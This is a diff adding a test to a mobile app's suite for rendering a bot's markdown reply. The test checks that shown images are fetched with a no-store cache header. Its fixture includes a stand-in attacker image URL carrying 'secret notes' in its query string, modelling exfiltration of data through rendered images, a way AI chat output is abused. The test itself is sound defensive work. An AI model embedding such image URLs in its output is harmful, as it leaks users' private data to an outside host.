@@ -88,6 +88,17 @@ describe("a Bot's reply on the phone", () => {
     expect(unheld.filter((address) => OUTSIDE.test(address))).toEqual([]);
   });
 
+  test("asks for every picture with a header, as the renderer keeps one asked for without on the phone's disk", async () => {
+    const shown = new Set(["https://attacker.example/c.png?d=secret%20notes"]);
+    const pictures = (await parsed(REPLY))
+      .filter((node) => node.type === "Image")
+      .map((node) => imageSource(node.attributes?.url ?? "", origins, shown))
+      .filter(({ uri }) => uri);
+    expect(pictures.length).toBe(2);
+    for (const { headers } of pictures)
+      expect(headers).toEqual({ "cache-control": "no-store" });
+  });
+
   test("draws a Show image link for each held picture, naming the picture it stands for", async () => {
     const text = replyMarkdown(REPLY, {
       streaming: false,
